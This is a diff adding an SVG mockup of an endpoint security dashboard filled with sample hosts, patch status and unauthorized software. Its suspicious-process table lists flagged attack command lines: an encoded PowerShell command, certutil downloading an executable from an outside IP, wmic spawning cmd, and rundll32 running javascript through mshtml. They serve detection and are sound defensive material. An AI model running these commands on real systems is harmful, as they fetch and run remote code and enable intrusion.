@@ -1,0 +1,230 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1080 1408" width="1080" height="1408" role="img" aria-label="Endpoint Security Dashboard with sample data"><title>Endpoint Security Dashboard with sample data</title><style>text{font-family:Inter,system-ui,-apple-system,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;white-space:pre}.m{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace}</style><rect width="1080" height="1408" fill="#0f172a"/><rect x="0" y="0" width="1080" height="1408" fill="#0f172a"/>
+<rect x="0" y="59" width="1080" height="1" fill="#334155"/>
+<text x="24" y="37.3" font-size="22.4" font-weight="700" fill="#e2e8f0" textLength="320.4">Endpoint Security Dashboard</text>
+<rect x="356.9" y="19.5" width="170.7" height="20" rx="10.5" fill="none" stroke="#334155" stroke-width="1"/>
+<text x="367.4" y="33.7" font-size="12" fill="#94a3b8" textLength="149.7">Live · updated 2:29:32 AM</text>
+<rect x="16" y="84" width="516" height="169" rx="10" fill="#1e293b"/>
+<text x="36" y="116.8" font-size="13.6" font-weight="700" fill="#94a3b8" textLength="137.7">TOTAL ENDPOINTS</text>
+<text x="36" y="170.5" font-size="40" font-weight="700" fill="#38bdf8" textLength="44.2">10</text>
+<text x="36" y="212.6" font-size="16" fill="#e2e8f0" textLength="52.8">Online:</text>
+<text x="93.3" y="212.6" font-size="16" font-weight="700" fill="#e2e8f0" textLength="10.4">8</text>
+<text x="108.3" y="212.6" font-size="16" fill="#e2e8f0" textLength="63.7">· Offline:</text>
+<text x="176.5" y="212.6" font-size="16" font-weight="700" fill="#e2e8f0" textLength="10.1">2</text>
+<rect x="548" y="84" width="516" height="169" rx="10" fill="#1e293b"/>
+<text x="568" y="116.8" font-size="13.6" font-weight="700" fill="#94a3b8" textLength="166">ANTIVIRUS COVERAGE</text>
+<text x="568" y="170.5" font-size="40" font-weight="700" fill="#38bdf8" textLength="93.6">80%</text>
+<text x="568" y="212.6" font-size="16" fill="#e2e8f0" textLength="385">2 endpoint(s) need attention: SRV-WEB1, WKS-056</text>
+<rect x="16" y="269" width="1048" height="483" rx="10" fill="#1e293b"/>
+<text x="36" y="301.8" font-size="13.6" font-weight="700" fill="#94a3b8" textLength="86">ENDPOINTS</text>
+<text x="947.7" y="301.8" font-size="13.6" fill="#38bdf8" textLength="96.3">Download CSV</text>
+<rect x="36.5" y="318.5" width="299" height="30" rx="6" fill="#0f172a" stroke="#64748b" stroke-width="1"/>
+<text x="47" y="338.5" font-size="14.4" fill="#757575" textLength="247.3">Search name, department or system</text>
+<rect x="346.5" y="317.5" width="149" height="32" rx="6" fill="#0f172a" stroke="#64748b" stroke-width="1"/>
+<text x="361" y="338.5" font-size="14.4" fill="#e2e8f0" textLength="88.2">All endpoints</text>
+<path d="M478 331.5l4 4 4-4" fill="none" stroke="#e2e8f0" stroke-width="1.6"/>
+<text x="506" y="339.1" font-size="16" fill="#94a3b8" textLength="137">10 of 10 endpoints</text>
+<rect x="36" y="390.5" width="105.6" height="1" fill="#334155"/>
+<text x="44" y="379.5" font-size="14.4" font-weight="700" fill="#e2e8f0" textLength="32.9">Host</text>
+<rect x="141.6" y="390.5" width="101.8" height="1" fill="#334155"/>
+<text x="149.6" y="379.5" font-size="14.4" font-weight="700" fill="#e2e8f0" textLength="83.9">Department</text>
+<rect x="243.3" y="390.5" width="170.2" height="1" fill="#334155"/>
+<text x="251.3" y="379.5" font-size="14.4" font-weight="700" fill="#e2e8f0" textLength="53">System</text>
+<rect x="413.6" y="390.5" width="62.6" height="1" fill="#334155"/>
+<text x="421.6" y="379.5" font-size="14.4" font-weight="700" fill="#e2e8f0" textLength="45.4">Status</text>
+<rect x="476.1" y="390.5" width="377.2" height="1" fill="#334155"/>
+<text x="484.1" y="379.5" font-size="14.4" font-weight="700" fill="#e2e8f0" textLength="111.4">Needs attention</text>
+<rect x="853.3" y="390.5" width="190.7" height="1" fill="#334155"/>
+<text x="861.3" y="379.5" font-size="14.4" font-weight="700" fill="#e2e8f0" textLength="67.4">Last seen</text>
+<rect x="36" y="424.5" width="105.6" height="1" fill="#334155"/>
+<text x="44" y="413.5" font-size="14.4" fill="#e2e8f0" textLength="84.7">LNX-DEV-01</text>
+<rect x="141.6" y="424.5" width="101.8" height="1" fill="#334155"/>
+<text x="149.6" y="413.5" font-size="14.4" fill="#e2e8f0" textLength="81.2">Engineering</text>
+<rect x="243.3" y="424.5" width="170.2" height="1" fill="#334155"/>
+<text x="251.3" y="413.5" font-size="14.4" fill="#e2e8f0" textLength="93.3">Ubuntu 24.04</text>
+<rect x="413.6" y="424.5" width="62.6" height="1" fill="#334155"/>
+<text x="421.6" y="413.5" font-size="14.4" fill="#4ade80" textLength="43.4">Online</text>
+<rect x="476.1" y="424.5" width="377.2" height="1" fill="#334155"/>
+<text x="484.1" y="413.5" font-size="14.4" fill="#e2e8f0" textLength="7.2">–</text>
+<rect x="853.3" y="424.5" width="190.7" height="1" fill="#334155"/>
+<text x="861.3" y="413.5" font-size="14.4" fill="#e2e8f0" textLength="165.3">12/22/2026, 2:29:29 AM</text>
+<rect x="36" y="458.5" width="105.6" height="1" fill="#334155"/>
+<text x="44" y="447.5" font-size="14.4" fill="#e2e8f0" textLength="87.6">LNX-DEV-02</text>
+<rect x="141.6" y="458.5" width="101.8" height="1" fill="#334155"/>
+<text x="149.6" y="447.5" font-size="14.4" fill="#e2e8f0" textLength="81.2">Engineering</text>
+<rect x="243.3" y="458.5" width="170.2" height="1" fill="#334155"/>
+<text x="251.3" y="447.5" font-size="14.4" fill="#e2e8f0" textLength="93.3">Ubuntu 24.04</text>
+<rect x="413.6" y="458.5" width="62.6" height="1" fill="#334155"/>
+<text x="421.6" y="447.5" font-size="14.4" fill="#f87171" textLength="45">Offline</text>
+<rect x="476.1" y="458.5" width="377.2" height="1" fill="#334155"/>
+<text x="484.1" y="447.5" font-size="14.4" fill="#e2e8f0" textLength="7.2">–</text>
+<rect x="853.3" y="458.5" width="190.7" height="1" fill="#334155"/>
+<text x="861.3" y="447.5" font-size="14.4" fill="#e2e8f0" textLength="171.1">12/22/2026, 12:29:29 AM</text>
+<rect x="36" y="492.5" width="105.6" height="1" fill="#334155"/>
+<text x="44" y="481.5" font-size="14.4" fill="#e2e8f0" textLength="60.8">SRV-DC1</text>
+<rect x="141.6" y="492.5" width="101.8" height="1" fill="#334155"/>
+<text x="149.6" y="481.5" font-size="14.4" fill="#e2e8f0" textLength="13.2">IT</text>
+<rect x="243.3" y="492.5" width="170.2" height="1" fill="#334155"/>
+<text x="251.3" y="481.5" font-size="14.4" fill="#e2e8f0" textLength="151.1">Windows Server 2022</text>
+<rect x="413.6" y="492.5" width="62.6" height="1" fill="#334155"/>
+<text x="421.6" y="481.5" font-size="14.4" fill="#4ade80" textLength="43.4">Online</text>
+<rect x="476.1" y="492.5" width="377.2" height="1" fill="#334155"/>
+<text x="484.1" y="481.5" font-size="14.4" fill="#e2e8f0" textLength="7.2">–</text>
+<rect x="853.3" y="492.5" width="190.7" height="1" fill="#334155"/>
+<text x="861.3" y="481.5" font-size="14.4" fill="#e2e8f0" textLength="165.3">12/22/2026, 2:29:29 AM</text>
+<rect x="36" y="526.5" width="105.6" height="1" fill="#334155"/>
+<text x="44" y="515.5" font-size="14.4" fill="#e2e8f0" textLength="71.5">SRV-WEB1</text>
+<rect x="141.6" y="526.5" width="101.8" height="1" fill="#334155"/>
+<text x="149.6" y="515.5" font-size="14.4" fill="#e2e8f0" textLength="13.2">IT</text>
+<rect x="243.3" y="526.5" width="170.2" height="1" fill="#334155"/>
+<text x="251.3" y="515.5" font-size="14.4" fill="#e2e8f0" textLength="93.3">Ubuntu 24.04</text>
+<rect x="413.6" y="526.5" width="62.6" height="1" fill="#334155"/>
+<text x="421.6" y="515.5" font-size="14.4" fill="#4ade80" textLength="43.4">Online</text>
+<rect x="476.1" y="526.5" width="377.2" height="1" fill="#334155"/>
+<text x="484.1" y="515.5" font-size="14.4" fill="#fbbf24" textLength="354.3">no antivirus, 1 critical update(s), 1 security update(s)</text>
+<rect x="853.3" y="526.5" width="190.7" height="1" fill="#334155"/>
+<text x="861.3" y="515.5" font-size="14.4" fill="#e2e8f0" textLength="165.3">12/22/2026, 2:29:29 AM</text>
+<rect x="36" y="560.5" width="105.6" height="1" fill="#334155"/>
+<text x="44" y="549.5" font-size="14.4" fill="#e2e8f0" textLength="66.8">WKS-034</text>
+<rect x="141.6" y="560.5" width="101.8" height="1" fill="#334155"/>
+<text x="149.6" y="549.5" font-size="14.4" fill="#e2e8f0" textLength="13.2">IT</text>
+<rect x="243.3" y="560.5" width="170.2" height="1" fill="#334155"/>
+<text x="251.3" y="549.5" font-size="14.4" fill="#e2e8f0" textLength="78.5">Windows 11</text>
+<rect x="413.6" y="560.5" width="62.6" height="1" fill="#334155"/>
+<text x="421.6" y="549.5" font-size="14.4" fill="#4ade80" textLength="43.4">Online</text>
+<rect x="476.1" y="560.5" width="377.2" height="1" fill="#334155"/>
+<text x="484.1" y="549.5" font-size="14.4" fill="#e2e8f0" textLength="7.2">–</text>
+<rect x="853.3" y="560.5" width="190.7" height="1" fill="#334155"/>
+<text x="861.3" y="549.5" font-size="14.4" fill="#e2e8f0" textLength="165.3">12/22/2026, 2:29:29 AM</text>
+<rect x="36" y="594.5" width="105.6" height="1" fill="#334155"/>
+<text x="44" y="583.5" font-size="14.4" fill="#e2e8f0" textLength="66.7">WKS-042</text>
+<rect x="141.6" y="594.5" width="101.8" height="1" fill="#334155"/>
+<text x="149.6" y="583.5" font-size="14.4" fill="#e2e8f0" textLength="36.8">Sales</text>
+<rect x="243.3" y="594.5" width="170.2" height="1" fill="#334155"/>
+<text x="251.3" y="583.5" font-size="14.4" fill="#e2e8f0" textLength="78.5">Windows 11</text>
+<rect x="413.6" y="594.5" width="62.6" height="1" fill="#334155"/>
+<text x="421.6" y="583.5" font-size="14.4" fill="#4ade80" textLength="43.4">Online</text>
+<rect x="476.1" y="594.5" width="377.2" height="1" fill="#334155"/>
+<text x="484.1" y="583.5" font-size="14.4" fill="#fbbf24" textLength="272.9">2 critical update(s), 2 security update(s)</text>
+<rect x="853.3" y="594.5" width="190.7" height="1" fill="#334155"/>
+<text x="861.3" y="583.5" font-size="14.4" fill="#e2e8f0" textLength="165.3">12/22/2026, 2:29:29 AM</text>
+<rect x="36" y="628.5" width="105.6" height="1" fill="#334155"/>
+<text x="44" y="617.5" font-size="14.4" fill="#e2e8f0" textLength="66.3">WKS-056</text>
+<rect x="141.6" y="628.5" width="101.8" height="1" fill="#334155"/>
+<text x="149.6" y="617.5" font-size="14.4" fill="#e2e8f0" textLength="20">HR</text>
+<rect x="243.3" y="628.5" width="170.2" height="1" fill="#334155"/>
+<text x="251.3" y="617.5" font-size="14.4" fill="#e2e8f0" textLength="78.5">Windows 11</text>
+<rect x="413.6" y="628.5" width="62.6" height="1" fill="#334155"/>
+<text x="421.6" y="617.5" font-size="14.4" fill="#4ade80" textLength="43.4">Online</text>
+<rect x="476.1" y="628.5" width="377.2" height="1" fill="#334155"/>
+<text x="484.1" y="617.5" font-size="14.4" fill="#fbbf24" textLength="354.3">no antivirus, 1 critical update(s), 1 security update(s)</text>
+<rect x="853.3" y="628.5" width="190.7" height="1" fill="#334155"/>
+<text x="861.3" y="617.5" font-size="14.4" fill="#e2e8f0" textLength="165.3">12/22/2026, 2:29:29 AM</text>
+<rect x="36" y="662.5" width="105.6" height="1" fill="#334155"/>
+<text x="44" y="651.5" font-size="14.4" fill="#e2e8f0" textLength="66.5">WKS-089</text>
+<rect x="141.6" y="662.5" width="101.8" height="1" fill="#334155"/>
+<text x="149.6" y="651.5" font-size="14.4" fill="#e2e8f0" textLength="53.7">Finance</text>
+<rect x="243.3" y="662.5" width="170.2" height="1" fill="#334155"/>
+<text x="251.3" y="651.5" font-size="14.4" fill="#e2e8f0" textLength="78.5">Windows 11</text>
+<rect x="413.6" y="662.5" width="62.6" height="1" fill="#334155"/>
+<text x="421.6" y="651.5" font-size="14.4" fill="#f87171" textLength="45">Offline</text>
+<rect x="476.1" y="662.5" width="377.2" height="1" fill="#334155"/>
+<text x="484.1" y="651.5" font-size="14.4" fill="#fbbf24" textLength="273.1">3 critical update(s), 3 security update(s)</text>
+<rect x="853.3" y="662.5" width="190.7" height="1" fill="#334155"/>
+<text x="861.3" y="651.5" font-size="14.4" fill="#e2e8f0" textLength="171.1">12/22/2026, 12:29:29 AM</text>
+<rect x="36" y="696.5" width="105.6" height="1" fill="#334155"/>
+<text x="44" y="685.5" font-size="14.4" fill="#e2e8f0" textLength="63.4">WKS-091</text>
+<rect x="141.6" y="696.5" width="101.8" height="1" fill="#334155"/>
+<text x="149.6" y="685.5" font-size="14.4" fill="#e2e8f0" textLength="53.7">Finance</text>
+<rect x="243.3" y="696.5" width="170.2" height="1" fill="#334155"/>
+<text x="251.3" y="685.5" font-size="14.4" fill="#e2e8f0" textLength="78.5">Windows 11</text>
+<rect x="413.6" y="696.5" width="62.6" height="1" fill="#334155"/>
+<text x="421.6" y="685.5" font-size="14.4" fill="#4ade80" textLength="43.4">Online</text>
+<rect x="476.1" y="696.5" width="377.2" height="1" fill="#334155"/>
+<text x="484.1" y="685.5" font-size="14.4" fill="#e2e8f0" textLength="7.2">–</text>
+<rect x="853.3" y="696.5" width="190.7" height="1" fill="#334155"/>
+<text x="861.3" y="685.5" font-size="14.4" fill="#e2e8f0" textLength="165.3">12/22/2026, 2:29:29 AM</text>
+<rect x="36" y="730.5" width="105.6" height="1" fill="#334155"/>
+<text x="44" y="719.5" font-size="14.4" fill="#e2e8f0" textLength="62.3">WKS-127</text>
+<rect x="141.6" y="730.5" width="101.8" height="1" fill="#334155"/>
+<text x="149.6" y="719.5" font-size="14.4" fill="#e2e8f0" textLength="68.2">Marketing</text>
+<rect x="243.3" y="730.5" width="170.2" height="1" fill="#334155"/>
+<text x="251.3" y="719.5" font-size="14.4" fill="#e2e8f0" textLength="78.5">Windows 11</text>
+<rect x="413.6" y="730.5" width="62.6" height="1" fill="#334155"/>
+<text x="421.6" y="719.5" font-size="14.4" fill="#4ade80" textLength="43.4">Online</text>
+<rect x="476.1" y="730.5" width="377.2" height="1" fill="#334155"/>
+<text x="484.1" y="719.5" font-size="14.4" fill="#e2e8f0" textLength="7.2">–</text>
+<rect x="853.3" y="730.5" width="190.7" height="1" fill="#334155"/>
+<text x="861.3" y="719.5" font-size="14.4" fill="#e2e8f0" textLength="165.3">12/22/2026, 2:29:29 AM</text>
+<rect x="16" y="768" width="1048" height="200" rx="10" fill="#1e293b"/>
+<text x="36" y="800.8" font-size="13.6" font-weight="700" fill="#94a3b8" textLength="151.9">PATCH COMPLIANCE</text>
+<text x="36" y="831.6" font-size="16" fill="#e2e8f0" textLength="53.1">Critical</text>
+<rect x="128" y="819" width="856" height="14" rx="4" fill="#334155"/>
+<rect x="128" y="819" width="513.6" height="14" fill="#38bdf8"/>
+<text x="1008.3" y="831.6" font-size="16" fill="#e2e8f0" textLength="35.7">60%</text>
+<text x="36" y="861.6" font-size="16" fill="#e2e8f0" textLength="62.9">Security</text>
+<rect x="128" y="849" width="856" height="14" rx="4" fill="#334155"/>
+<rect x="128" y="849" width="513.6" height="14" fill="#38bdf8"/>
+<text x="1008.3" y="861.6" font-size="16" fill="#e2e8f0" textLength="35.7">60%</text>
+<text x="36" y="891.6" font-size="16" fill="#e2e8f0" textLength="63">Optional</text>
+<rect x="128" y="879" width="856" height="14" rx="4" fill="#334155"/>
+<rect x="128" y="879" width="513.6" height="14" fill="#38bdf8"/>
+<text x="1008.3" y="891.6" font-size="16" fill="#e2e8f0" textLength="35.7">60%</text>
+<text x="36" y="927.6" font-size="16" fill="#fbbf24" textLength="618">⚠ 4 systems missing critical patches: SRV-WEB1, WKS-042, WKS-056, WKS-089</text>
+<rect x="16" y="984" width="1048" height="238" rx="10" fill="#1e293b"/>
+<text x="36" y="1016.8" font-size="13.6" font-weight="700" fill="#94a3b8" textLength="351.2">SUSPICIOUS PROCESS EXECUTIONS (LAST 24H)</text>
+<text x="947.7" y="1016.8" font-size="13.6" fill="#38bdf8" textLength="96.3">Download CSV</text>
+<rect x="36" y="1064.5" width="90.1" height="1" fill="#334155"/>
+<text x="44" y="1053.5" font-size="14.4" font-weight="700" fill="#e2e8f0" textLength="35.2">Time</text>
+<rect x="126.1" y="1064.5" width="98.3" height="1" fill="#334155"/>
+<text x="134.1" y="1053.5" font-size="14.4" font-weight="700" fill="#e2e8f0" textLength="32.9">Host</text>
+<rect x="224.4" y="1064.5" width="563.7" height="1" fill="#334155"/>
+<text x="232.4" y="1053.5" font-size="14.4" font-weight="700" fill="#e2e8f0" textLength="100.9">Command line</text>
+<rect x="788.1" y="1064.5" width="255.9" height="1" fill="#334155"/>
+<text x="796.1" y="1053.5" font-size="14.4" font-weight="700" fill="#e2e8f0" textLength="89.5">Why flagged</text>
+<rect x="36" y="1098.5" width="90.1" height="1" fill="#334155"/>
+<text x="44" y="1087.5" font-size="14.4" fill="#e2e8f0" textLength="64.1">01:54 AM</text>
+<rect x="126.1" y="1098.5" width="98.3" height="1" fill="#334155"/>
+<text x="134.1" y="1087.5" font-size="14.4" fill="#e2e8f0" textLength="66.7">WKS-042</text>
+<rect x="224.4" y="1098.5" width="563.7" height="1" fill="#334155"/>
+<text x="232.4" y="1087" font-size="14.4" fill="#e2e8f0" class="m" textLength="441.9">powershell.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBi...</text>
+<rect x="788.1" y="1098.5" width="255.9" height="1" fill="#334155"/>
+<text x="796.1" y="1087.5" font-size="14.4" fill="#e2e8f0" textLength="211.5">Encoded PowerShell command</text>
+<rect x="36" y="1132.5" width="90.1" height="1" fill="#334155"/>
+<text x="44" y="1121.5" font-size="14.4" fill="#e2e8f0" textLength="64">12:49 AM</text>
+<rect x="126.1" y="1132.5" width="98.3" height="1" fill="#334155"/>
+<text x="134.1" y="1121.5" font-size="14.4" fill="#e2e8f0" textLength="71.5">SRV-WEB1</text>
+<rect x="224.4" y="1132.5" width="563.7" height="1" fill="#334155"/>
+<text x="232.4" y="1121" font-size="14.4" fill="#e2e8f0" class="m" textLength="485.2">certutil.exe -urlcache -f http://203.0.113.7/a.exe a.exe</text>
+<rect x="788.1" y="1132.5" width="255.9" height="1" fill="#334155"/>
+<text x="796.1" y="1121.5" font-size="14.4" fill="#e2e8f0" textLength="209.3">certutil used to download a file</text>
+<rect x="36" y="1166.5" width="90.1" height="1" fill="#334155"/>
+<text x="44" y="1155.5" font-size="14.4" fill="#e2e8f0" textLength="56.9">11:16 PM</text>
+<rect x="126.1" y="1166.5" width="98.3" height="1" fill="#334155"/>
+<text x="134.1" y="1155.5" font-size="14.4" fill="#e2e8f0" textLength="66.5">WKS-089</text>
+<rect x="224.4" y="1166.5" width="563.7" height="1" fill="#334155"/>
+<text x="232.4" y="1155" font-size="14.4" fill="#e2e8f0" class="m" textLength="381.2">wmic.exe process call create &quot;cmd /c whoami&quot;</text>
+<rect x="788.1" y="1166.5" width="255.9" height="1" fill="#334155"/>
+<text x="796.1" y="1155.5" font-size="14.4" fill="#e2e8f0" textLength="191.1">WMI used to start a process</text>
+<rect x="36" y="1200.5" width="90.1" height="1" fill="#334155"/>
+<text x="44" y="1189.5" font-size="14.4" fill="#e2e8f0" textLength="60.3">10:01 PM</text>
+<rect x="126.1" y="1200.5" width="98.3" height="1" fill="#334155"/>
+<text x="134.1" y="1189.5" font-size="14.4" fill="#e2e8f0" textLength="62.3">WKS-127</text>
+<rect x="224.4" y="1200.5" width="563.7" height="1" fill="#334155"/>
+<text x="232.4" y="1189" font-size="14.4" fill="#e2e8f0" class="m" textLength="476.5">rundll32.exe javascript:&quot;\..\mshtml,RunHTMLApplication&quot;</text>
+<rect x="788.1" y="1200.5" width="255.9" height="1" fill="#334155"/>
+<text x="796.1" y="1189.5" font-size="14.4" fill="#e2e8f0" textLength="192.3">rundll32 running script code</text>
+<rect x="16" y="1238" width="1048" height="146" rx="10" fill="#1e293b"/>
+<text x="36" y="1270.8" font-size="13.6" font-weight="700" fill="#94a3b8" textLength="204.1">UNAUTHORIZED SOFTWARE</text>
+<circle cx="44" cy="1297" r="2.5" fill="#e2e8f0"/>
+<text x="56" y="1301.6" font-size="16" font-weight="700" fill="#e2e8f0" textLength="97.2">TeamViewer</text>
+<text x="157.7" y="1301.6" font-size="16" fill="#e2e8f0" textLength="135.6">on WKS-056 (HR)</text>
+<rect x="301.4" y="1289" width="77.2" height="17" rx="4" fill="#f87171"/>
+<text x="307.4" y="1301.7" font-size="12" fill="#0f172a" textLength="65.2">Investigate!</text>
+<circle cx="44" cy="1323" r="2.5" fill="#e2e8f0"/>
+<text x="56" y="1327.6" font-size="16" font-weight="700" fill="#e2e8f0" textLength="70.6">AnyDesk</text>
+<text x="131.1" y="1327.6" font-size="16" fill="#e2e8f0" textLength="169.7">on WKS-091 (Finance)</text>
+<rect x="308.9" y="1315" width="77.2" height="17" rx="4" fill="#f87171"/>
+<text x="314.9" y="1327.7" font-size="12" fill="#0f172a" textLength="65.2">Investigate!</text>
+<circle cx="44" cy="1349" r="2.5" fill="#e2e8f0"/>
+<text x="56" y="1353.6" font-size="16" font-weight="700" fill="#e2e8f0" textLength="94.5">Tor Browser</text>
+<text x="155" y="1353.6" font-size="16" fill="#e2e8f0" textLength="128.6">on WKS-034 (IT)</text></svg>
